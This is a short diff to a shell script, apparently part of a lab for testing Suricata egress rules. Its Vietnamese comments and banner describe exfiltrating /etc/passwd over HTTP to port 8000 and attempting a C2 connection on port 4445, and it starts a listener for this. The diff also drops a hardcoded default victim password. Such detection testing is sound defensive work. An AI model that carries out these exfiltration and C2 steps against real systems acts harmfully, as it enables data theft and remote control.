@@ -2,7 +2,7 @@
 # Rò rỉ dữ liệu: gửi /etc/passwd ra ngoài qua HTTP và thử kết nối cổng C2.
 # -> luật Suricata egress (EXFIL /etc/passwd, C2 cổng nghi ngờ).
 source "$(dirname "$0")/common.sh"
-PASS="${VICTIM_PASSWORD:-Summer2026!}"
+need_victim_password
 ATK="$(python3 -c 'import socket;print(socket.gethostbyname(socket.gethostname()))' 2>/dev/null)"
 banner "Rò rỉ /etc/passwd qua HTTP -> ${ATK}:8000 và kết nối C2 ${ATK}:4445"
 ( setsid python3 -m http.server 8000 >/tmp/exfil.log 2>&1 & )
